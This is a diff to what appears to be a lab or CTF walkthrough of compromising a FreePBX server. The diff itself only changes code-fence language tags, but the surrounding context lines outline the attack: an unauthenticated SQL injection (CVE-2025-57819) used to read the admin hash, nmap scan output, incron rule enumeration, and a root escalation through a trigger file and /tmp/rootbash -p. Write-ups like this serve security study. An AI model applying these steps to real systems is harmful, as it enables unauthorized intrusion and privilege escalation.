@@ -34,7 +34,7 @@ This case provides context for reviewing request processing and mapping deployed
 
 ## Attack Chain Overview
 
-```
+```text
 Nmap → FreePBX on 80/443
   → CVE-2025-57819: Unauthenticated SQLi in EPM brand parameter
   → EXTRACTVALUE error-based: read admin SHA1 hash in 20-char chunks
@@ -70,7 +70,7 @@ nmap -sVC -p22,80,443 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 22/tcp  open  ssh    OpenSSH 7.4
 80/tcp  open  http   Apache/2.4.6 (CentOS) PHP/7.4.16
 443/tcp open  https  Apache/2.4.6 (CentOS) PHP/7.4.16
@@ -199,7 +199,7 @@ cat /etc/incron.d/*
 ```
 
 **incron rules:**
-```
+```text
 /usr/local/asterisk/ha_trigger  IN_CLOSE_WRITE  /usr/sbin/sysadmin_ha
 /usr/local/asterisk/incron      IN_CLOSE_WRITE  /usr/bin/sysadmin_manager --local $#
 /var/spool/asterisk/incron      IN_MODIFY,IN_ATTRIB,IN_CLOSE_WRITE /usr/bin/sysadmin_manager $#
@@ -255,7 +255,7 @@ echo "pwn" > /usr/local/asterisk/ha_trigger
 sleep 3 && /tmp/rootbash -p
 ```
 
-```
+```bash
 whoami
 # root
 ```
